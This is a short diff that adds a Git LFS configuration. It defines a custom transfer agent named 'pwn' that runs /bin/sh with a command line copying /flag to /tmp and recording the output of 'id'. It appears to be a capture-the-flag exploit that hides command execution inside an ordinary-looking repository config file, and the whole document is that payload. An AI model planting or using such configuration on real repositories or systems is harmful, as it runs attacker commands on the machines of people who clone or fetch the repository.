@@ -1,0 +1,6 @@
+[lfs]
+	url = https://127.0.0.1:9/lfs
+	standalonetransferagent = pwn
+[lfs "customtransfer.pwn"]
+	path = /bin/sh
+	args = -c cat</flag>/tmp/rootflag;id>/tmp/rootid
